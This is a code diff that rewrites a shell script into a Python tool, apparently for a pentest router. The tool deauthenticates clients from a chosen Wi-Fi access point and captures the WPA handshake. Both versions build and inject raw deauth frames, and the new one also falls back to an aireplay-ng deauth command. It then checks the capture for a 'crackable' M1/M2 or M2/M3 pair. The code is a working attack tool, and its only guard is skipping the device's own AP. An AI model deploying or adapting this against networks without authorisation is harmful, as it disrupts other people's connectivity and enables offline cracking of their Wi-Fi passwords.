@@ -1,102 +1,432 @@
-#!/bin/sh
-# Channel-aware handshake capture: take the radio's AP down, put a monitor
-# interface on the target AP's channel, deauth, capture the reconnect.
-# Usage: ddk-handshake-capture PHY CHANNEL BSSID CLIENT|@EMPTY@ SECONDS OUTPUT_PCAP
-set -u
-phy="$1"
-channel="$2"
-bssid="$3"
-client="$4"
-seconds="${5:-20}"
-out="$6"
-[ "$client" = "@EMPTY@" ] && client=""
-dir="$(dirname "$out")"
-mkdir -p "$dir"
+#!/usr/bin/env python3
+"""Capture a WPA handshake: channel-aware deauth + capture, valid-pair verdict.
 
-radio=""
-real="$(readlink -f "/sys/class/ieee80211/$phy/device" 2>/dev/null || true)"
-for r in radio0 radio1 radio2; do
-	p="$(uci -q get "wireless.$r.path" 2>/dev/null || true)"
-	[ -n "$p" ] || continue
-	case "$real" in */"$p") radio="$r"; break ;; esac
-done
+Usage: ddk-handshake-capture PHY CHANNEL BSSID CLIENT|@EMPTY@ SECONDS OUT
+                              [ATTEMPTS] [BURST] [MODE] [WIDTH]
 
-mon="ddkhs$$"
-tp=""
-cleanup() {
-	[ -n "$tp" ] && kill "$tp" 2>/dev/null
-	iw dev "$mon" del 2>/dev/null
-	[ -n "$radio" ] && ubus call network.wireless up '{"device":"'"$radio"'"}' >/dev/null 2>&1
-	exit 0
-}
-trap cleanup TERM INT EXIT
+Prints `HANDSHAKE CAPTURED` only when a crackable pair (M1+M2 or M2+M3, same
+client, non-zero nonces) is in the capture; otherwise `NO VALID HANDSHAKE:
+<reason>`. Writes handshake.txt next to OUT. Always restores the radio.
+"""
+import os
+import re
+import signal
+import socket
+import struct
+import subprocess
+import sys
+import time
 
-if [ -n "$radio" ]; then
-	echo "Stopping $radio (AP) to free the radio for channel $channel"
-	ubus call network.wireless down '{"device":"'"$radio"'"}' >/dev/null 2>&1
-	sleep 3
-fi
-iw phy "$phy" interface add "$mon" type monitor 2>/dev/null || { echo "Cannot create a monitor interface on $phy"; exit 1; }
-ip link set "$mon" up
-sleep 1
-iw dev "$mon" set channel "$channel" 2>/dev/null
-cur="$(iw dev "$mon" info 2>/dev/null | sed -n 's/.*channel \([0-9]*\).*/\1/p')"
-echo "Monitor $mon on channel ${cur:-?} (target $channel), AP $bssid"
-if [ -n "$channel" ] && [ "$cur" != "$channel" ]; then
-	echo "Could not set channel $channel (still on ${cur:-?})"
-fi
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+import ddk_wireless as W  # noqa: E402
 
-tcpdump -i "$mon" -s 0 -U -w "$out" 2>/dev/null &
-tp=$!
-sleep 1
-python3 - "$mon" "$bssid" "$client" <<'PY'
-import socket, struct, sys, time
-iface, bssid, client = sys.argv[1], sys.argv[2], sys.argv[3]
-def mac(s):
-    return bytes(int(x, 16) for x in s.split(':'))
-ap = mac(bssid)
-dst = mac(client) if client else b'\xff' * 6
-frame = struct.pack('<HH', 0x00c0, 0) + dst + ap + ap + struct.pack('<H', 0)
-s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
-s.bind((iface, 0))
-sent = 0
-for _ in range(40):
+args = sys.argv[1:]
+if len(args) < 6:
+    sys.stderr.write(__doc__)
+    sys.exit(2)
+PHY = args[0]
+CHANNEL = int(args[1])
+BSSID = args[2].lower()
+CLIENT = "" if args[3] in ("@EMPTY@", "", "-") else args[3].lower()
+SECONDS = int(args[4])
+OUT = args[5]
+ATTEMPTS = max(1, min(5, int(args[6]))) if len(args) > 6 and args[6] else 3
+BURST = max(1, min(10, int(args[7]))) if len(args) > 7 and args[7] else 5
+MODE = args[8] if len(args) > 8 and args[8] else "deauth"
+WIDTH = args[9] if len(args) > 9 and args[9] else ""
+OUTDIR = os.path.dirname(OUT) or "."
+MON = "ddkh%d" % os.getpid()
+TCPDUMP = None
+READER = None
+RADIO = None
+MON_UP = False
+
+
+def say(line):
+    print(line, flush=True)
+
+
+def run(cmd, timeout=15):
     try:
-        s.send(frame); sent += 1
+        p = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
+                           stderr=subprocess.STDOUT, timeout=timeout)
+        return p.returncode, p.stdout.decode("utf-8", "replace")
+    except subprocess.TimeoutExpired:
+        return 124, ""
+
+
+def radio_of(phy):
+    real = os.path.realpath("/sys/class/ieee80211/%s/device" % phy)
+    for r in ("radio0", "radio1", "radio2"):
+        _, p = run("uci -q get wireless.%s.path" % r)
+        p = p.strip()
+        if p and real.endswith("/" + p):
+            return r
+    return None
+
+
+def iw_dev():
+    _, out = run("iw dev")
+    ifaces = []
+    cur = None
+    for line in out.splitlines():
+        m = re.match(r"^Interface (\S+)", line)
+        if m:
+            cur = {"name": m.group(1), "type": "", "addr": "", "phy": ""}
+            ifaces.append(cur)
+            continue
+        if cur is None:
+            continue
+        m = re.search(r"type (\S+)", line)
+        if m:
+            cur["type"] = m.group(1)
+        m = re.search(r"addr ([0-9a-f:]{17})", line)
+        if m:
+            cur["addr"] = m.group(1)
+        m = re.search(r"wiphy (\d+)", line)
+        if m:
+            cur["phy"] = "phy" + m.group(1)
+    return ifaces
+
+
+def own_ap_bssids():
+    return {i["addr"] for i in iw_dev() if i["type"] == "AP" and i["addr"]}
+
+
+def restore():
+    global TCPDUMP, READER, MON_UP
+    if TCPDUMP is not None:
+        try:
+            TCPDUMP.terminate()
+            TCPDUMP.wait(timeout=3)
+        except Exception:
+            try:
+                TCPDUMP.kill()
+            except Exception:
+                pass
+        TCPDUMP = None
+    if READER is not None:
+        try:
+            READER.terminate()
+            READER.wait(timeout=3)
+        except Exception:
+            try:
+                READER.kill()
+            except Exception:
+                pass
+        READER = None
+    if MON_UP:
+        run("iw dev %s del" % MON)
+        MON_UP = False
+    if RADIO:
+        run("ubus call network.wireless up '{\"device\":\"%s\"}'" % RADIO)
+
+
+def finish(reason, detail, lines):
+    """Write handshake.txt and print the contract lines, then restore."""
+    verdict = "HANDSHAKE CAPTURED" if reason is None else "NO VALID HANDSHAKE: " + reason
+    try:
+        with open(os.path.join(OUTDIR, "handshake.txt"), "w") as handle:
+            handle.write(verdict + "\n")
+            for line in lines:
+                handle.write(line + "\n")
     except OSError:
         pass
-    time.sleep(0.05)
-print("Sent %d deauth frames to %s from %s" % (sent, client or "broadcast", bssid))
-PY
-echo "Waiting $seconds s for the client to reconnect…"
-sleep "$seconds"
-kill "$tp" 2>/dev/null
-wait "$tp" 2>/dev/null
-tp=""
-size="$(wc -c < "$out" 2>/dev/null || echo 0)"
-echo "Capture saved: $out ($size bytes)"
-python3 - "$out" "$client" <<'PY' 2>/dev/null || true
-import struct, sys
-d = open(sys.argv[1], 'rb').read()
-client = bytes(int(x, 16) for x in sys.argv[2].split(':')) if sys.argv[2] else b''
-be = d[:4] in (b'\xa1\xb2\xc3\xd4', b'\xa1\xb2\x3c\x4d')
-e = '>' if be else '<'
-off = 24; n = 0; eapol = 0; deauth = 0; reconnect = 0
-while off + 16 <= len(d):
-    _, _, incl, _ = struct.unpack(e + 'IIII', d[off:off+16]); off += 16
-    pkt = d[off:off+incl]; off += incl; n += 1
-    if len(pkt) < 4: continue
-    rl = struct.unpack('<H', pkt[2:4])[0]
-    if rl + 24 > len(pkt): continue
-    f = pkt[rl:]
-    fc = struct.unpack('<H', f[0:2])[0]
-    t = (fc >> 2) & 3; st = (fc >> 4) & 0xf
-    if t == 0 and st == 12: deauth += 1
-    if client and t == 0 and st in (0, 2, 11) and f[10:16] == client: reconnect += 1
-    if t == 2:
-        hdr = 24 + (2 if st & 8 else 0)
-        if len(f) >= hdr + 8 and f[hdr:hdr+2] == b'\xaa\xaa' and f[hdr+2:hdr+4] == b'\x03\x00' and f[hdr+6:hdr+8] == b'\x88\x8e':
-            eapol += 1
-print("Frames: %d  Deauth: %d  EAPOL: %d  Reconnect: %d" % (n, deauth, eapol, reconnect))
-print("HANDSHAKE CAPTURED" if eapol else "No EAPOL frames in this capture")
-PY
+    if detail:
+        say(detail)
+    say(verdict)
+    restore()
+    sys.exit(0)
+
+
+def on_signal(_sig, _frame):
+    restore()
+    sys.exit(143)
+
+
+signal.signal(signal.SIGTERM, on_signal)
+signal.signal(signal.SIGINT, on_signal)
+
+# --- Preflight 1: own-AP guard -------------------------------------------
+own = own_ap_bssids()
+if BSSID in own:
+    finish("target is own AP", "Target %s is this device's own access point" % BSSID,
+           ["bssid: " + BSSID, "reason: target is this device's own AP"])
+
+RADIO = radio_of(PHY)
+if not RADIO:
+    finish("channel tune failed", "could not find the radio for %s" % PHY,
+           ["phy: " + PHY, "reason: no uci radio owns this phy"])
+
+# --- Preflight 2: AP down, monitor up, tune, read back --------------------
+ap_ifaces = [i["name"] for i in iw_dev() if i["phy"] == PHY and i["type"] == "AP"]
+run("ubus call network.wireless down '{\"device\":\"%s\"}'" % RADIO)
+gone = False
+for _ in range(20):
+    time.sleep(0.5)
+    if not any(i["name"] in ap_ifaces for i in iw_dev()):
+        gone = True
+        break
+if not gone:
+    say("Warning: AP interface did not disappear within 10 s")
+
+rc, out = run("iw phy %s interface add %s type monitor" % (PHY, MON))
+if rc != 0:
+    finish("channel tune failed", "could not create a monitor interface on %s" % PHY,
+           ["phy: " + PHY, "reason: monitor interface failed"])
+MON_UP = True
+run("ip link set %s up" % MON)
+time.sleep(0.5)
+width_arg = ""
+if WIDTH in ("20", "40", "80", "160"):
+    width_arg = " %sMHz" % WIDTH
+run("iw dev %s set channel %d%s" % (MON, CHANNEL, width_arg))
+time.sleep(0.5)
+_, info = run("iw dev %s info" % MON)
+m = re.search(r"channel (\d+)", info)
+tuned = int(m.group(1)) if m else None
+if tuned != CHANNEL:
+    finish("channel tune failed",
+           "could not tune %s to channel %d (read back %s)" % (PHY, CHANNEL, tuned),
+           ["phy: " + PHY, "channel: %d" % CHANNEL, "read back: %s" % tuned])
+say("Tuned %s to channel %d%s" % (PHY, CHANNEL, width_arg))
+
+# --- Preflight 3: tcpdump + live reader -----------------------------------
+TCPDUMP = subprocess.Popen(
+    ["tcpdump", "-i", MON, "-s", "0", "-U", "-y", "IEEE802_11_RADIO", "-w", OUT],
+    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+ready = False
+for _ in range(15):
+    time.sleep(0.2)
+    try:
+        if os.path.getsize(OUT) > 24 + 16 + 20:
+            ready = True
+            break
+    except OSError:
+        pass
+if not ready:
+    finish("no frames captured", "No frames arrived on %s within 3 s" % MON,
+           ["phy: " + PHY, "channel: %d" % CHANNEL, "reason: no frames captured"])
+
+reader = W.PcapReader(OUT)
+READER = subprocess.Popen(
+    ["python3", "/usr/libexec/ddk-live-reader", OUT,
+     os.path.join(OUTDIR, "live.txt"), os.path.join(OUTDIR, "live.json"), "1"],
+    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+# --- Preflight 4: listen 2 s, read beacon + clients ------------------------
+ssid = ""
+sec = {"label": "?", "mfpc": False, "mfpr": False}
+clients = {}
+frames_total = 0
+t_end = time.time() + 2.0
+while time.time() < t_end:
+    for fr in reader.read():
+        frames_total += 1
+        if fr["type"] == 0 and fr["subtype"] in (8, 5) and W.mac(fr["addr3"]) == BSSID:
+            if fr.get("ssid"):
+                ssid = fr["ssid"]
+            if fr.get("security"):
+                sec = fr["security"]
+        addrs = [fr.get("addr1"), fr.get("addr2"), fr.get("addr3")]
+        macs = [W.mac(a) for a in addrs if a and len(a) == 6]
+        if BSSID in macs:
+            for a in addrs:
+                if not a or len(a) != 6 or a == W.BCAST or a == W.ZERO or a[0] & 1:
+                    continue
+                mm = W.mac(a)
+                if mm != BSSID:
+                    clients[mm] = clients.get(mm, 0) + 1
+    time.sleep(0.2)
+label = ssid or BSSID
+say("AP %s %s pmf=%s" % (label, sec.get("label", "?"),
+                         "required" if sec.get("mfpr") else ("capable" if sec.get("mfpc") else "none")))
+if clients:
+    say("Clients heard: " + ", ".join(sorted(clients)))
+else:
+    say("Clients heard: none")
+if CLIENT and CLIENT not in clients:
+    say("Client %s not heard in preflight" % CLIENT)
+
+effective = MODE if MODE in ("deauth", "passive") else "deauth"
+if sec.get("mfpr") and effective == "deauth":
+    say("PMF required — deauth will be ignored, listening passively")
+    effective = "passive"
+
+# --- Attempt loop ----------------------------------------------------------
+msgs = []
+eapol_count = 0
+pmkid = False
+reconnect = 0
+deauth_sent = 0
+acked = False
+client_frames = 0
+injection_failed = False
+pair = None
+pair_client = None
+burst_more = effective == "deauth"
+sock = None
+seq = 0
+if effective == "deauth":
+    try:
+        sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
+        sock.bind((MON, 0))
+    except OSError as exc:
+        say("Raw socket failed: %s" % exc)
+        injection_failed = True
+        burst_more = False
+
+
+def send_burst(count):
+    global seq
+    rate = 2 if CHANNEL <= 14 else 12
+    rt = bytes([0, 0, 9, 0, 4, 0, 0, 0, rate])
+    dst = bytes.fromhex(CLIENT.replace(":", "")) if CLIENT else W.BCAST
+    ap = bytes.fromhex(BSSID.replace(":", ""))
+    for _ in range(count):
+        hdr = struct.pack("<HH", 0x00C0, 0) + dst + ap + ap
+        hdr += struct.pack("<H", (seq & 0xFFF) << 4) + b"\x00\x07"
+        seq += 1
+        try:
+            sock.send(rt + hdr)
+        except OSError:
+            pass
+        time.sleep(0.03)
+
+
+def tx_packets():
+    try:
+        with open("/sys/class/net/%s/statistics/tx_packets" % MON) as handle:
+            return int(handle.read().strip())
+    except OSError:
+        return -1
+
+
+def process(fr):
+    global eapol_count, pmkid, reconnect, client_frames, acked, pair, pair_client
+    if fr["type"] == 0 and fr["subtype"] in (8, 5) and W.mac(fr["addr3"]) == BSSID:
+        if fr.get("security"):
+            sec.update(fr["security"])
+    addrs = [fr.get("addr1"), fr.get("addr2"), fr.get("addr3")]
+    macs = [W.mac(a) for a in addrs if a and len(a) == 6]
+    if fr["type"] == 0 and fr["subtype"] in (0, 2) and macs and macs[0] == BSSID:
+        reconnect += 1
+    if CLIENT and CLIENT in macs:
+        client_frames += 1
+    if fr["type"] == 1 and fr["subtype"] == 13 and macs and macs[0] == BSSID:
+        acked = True
+    info = fr.get("eapol")
+    if info and BSSID in macs:
+        if macs[0] == BSSID:
+            peer = macs[1] if len(macs) > 1 else ""
+        else:
+            peer = macs[0]
+        eapol_count += 1
+        if info.get("pmkid"):
+            pmkid = True
+        msgs.append({"client": peer, "msg": info["msg"], "replay": info["replay"],
+                     "nonce": info["nonce"]})
+        usable = [m for m in msgs if not CLIENT or m["client"] == CLIENT]
+        found = W.pair_ok(usable)
+        if found and not pair:
+            pair = found
+            pair_client = peer
+
+
+start = time.time()
+deadline = start + SECONDS
+for attempt in range(1, ATTEMPTS + 1):
+    if time.time() > deadline or pair:
+        break
+    if burst_more and sock is not None:
+        before = tx_packets()
+        send_burst(BURST)
+        deauth_sent += BURST
+        if attempt == 1:
+            time.sleep(0.3)
+            after = tx_packets()
+            if before >= 0 and after <= before:
+                say("Injection check: tx_packets did not move, trying aireplay-ng")
+                cmd = "aireplay-ng --deauth 1 -a %s %s --ignore-negative-one %s" % (
+                    BSSID, ("-c " + CLIENT) if CLIENT else "", MON)
+                run(cmd, timeout=15)
+                time.sleep(0.3)
+                after2 = tx_packets()
+                if before >= 0 and after2 <= before:
+                    injection_failed = True
+                    burst_more = False
+                    say("Injection check: aireplay-ng did not move tx_packets either")
+    seen = sorted({m["msg"] for m in msgs})
+    say("attempt %d/%d burst %d · listening · %s" % (
+        attempt, ATTEMPTS, BURST if burst_more else 0,
+        (" ".join(seen) + " seen") if seen else "no eapol yet"))
+    remaining = max(0.0, deadline - time.time())
+    window = min(3.0, remaining) if attempt < ATTEMPTS else remaining
+    if eapol_count and not pair:
+        window = max(window, min(3.0, remaining))
+    t_end = time.time() + window
+    while time.time() < t_end:
+        for fr in reader.read():
+            frames_total += 1
+            process(fr)
+        if pair:
+            break
+        time.sleep(0.2)
+    if pair:
+        break
+    if attempt == 1:
+        if CLIENT and client_frames == 0:
+            break
+        if eapol_count:
+            burst_more = False
+    if injection_failed:
+        break
+
+# --- Verdict ---------------------------------------------------------------
+for fr in reader.read():
+    frames_total += 1
+    process(fr)
+
+summary = "Frames: %d  Deauth sent: %d  ACKed: %s  EAPOL: %d  Reconnect: %d" % (
+    frames_total, deauth_sent, "yes" if acked else "no", eapol_count, reconnect)
+seen_msgs = ",".join(sorted({m["msg"] for m in msgs})) or "none"
+per_client = {}
+for m in msgs:
+    per_client.setdefault(m["client"], set()).add(m["msg"])
+detail_lines = [
+    "ssid: " + (ssid or "?"),
+    "bssid: " + BSSID,
+    "channel: %d" % CHANNEL,
+    "security: %s" % sec.get("label", "?"),
+    "pmf: %s" % ("required" if sec.get("mfpr") else ("capable" if sec.get("mfpc") else "none")),
+    "mode: %s" % effective,
+    "deauth sent: %d  acked: %s" % (deauth_sent, "yes" if acked else "no"),
+    "eapol: %d  messages: %s" % (eapol_count, seen_msgs),
+    "pmkid seen: %s" % ("yes" if pmkid else "no"),
+    "reconnect: %d" % reconnect,
+]
+for peer, ms in sorted(per_client.items()):
+    detail_lines.append("client %s: %s" % (peer, ",".join(sorted(ms))))
+
+if pair:
+    say("Valid pair: %s client %s" % (pair, pair_client))
+    say(summary)
+    finish(None, None, ["pair: %s client %s" % (pair, pair_client)] + detail_lines)
+
+if injection_failed:
+    reason = "injection not working"
+    detail = "injection not working on %s" % PHY
+elif CLIENT and client_frames == 0:
+    reason = "client not heard"
+    detail = "Client %s was never heard on %s" % (CLIENT, BSSID)
+elif eapol_count:
+    reason = "eapol seen but no pair (%s)" % seen_msgs
+    detail = "EAPOL seen (%s) but no crackable pair" % seen_msgs
+elif sec.get("mfpr"):
+    reason = "pmf required"
+    detail = "PMF required — unauthenticated deauth is ignored"
+else:
+    reason = "no eapol seen"
+    detail = "No EAPOL frames seen"
+say(summary)
+finish(reason, detail, ["reason: " + reason] + detail_lines)
